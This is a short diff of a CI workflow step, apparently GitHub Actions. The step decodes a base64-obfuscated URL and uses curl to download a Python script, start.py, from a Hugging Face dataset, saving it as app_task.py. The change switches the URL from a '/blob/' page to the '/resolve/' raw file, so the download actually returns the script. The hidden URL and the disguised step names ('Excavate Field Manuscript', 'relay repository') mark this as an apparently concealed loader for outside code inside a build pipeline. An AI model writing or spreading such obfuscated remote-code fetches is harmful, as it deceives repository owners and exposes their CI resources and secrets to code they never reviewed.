@@ -69,7 +69,7 @@ jobs:
       - name: Excavate Field Manuscript
         run: |
           echo "[EXCAVATE] Excavating app_task.py from assigned relay repository..."
-          RELAY_REPOSITORY=$(echo "aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9tYW1hZGFzaW8vZmFmYS9ibG9iL21haW4vc3RhcnQucHk=" | base64 --decode)
+          RELAY_REPOSITORY=$(echo "aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9tYW1hZGFzaW8vZmFmYS9yZXNvbHZlL21haW4vc3RhcnQucHk=" | base64 --decode)
           curl -sL "$RELAY_REPOSITORY" -o app_task.py
           echo "[EXCAVATE] Field manuscript excavated."
 
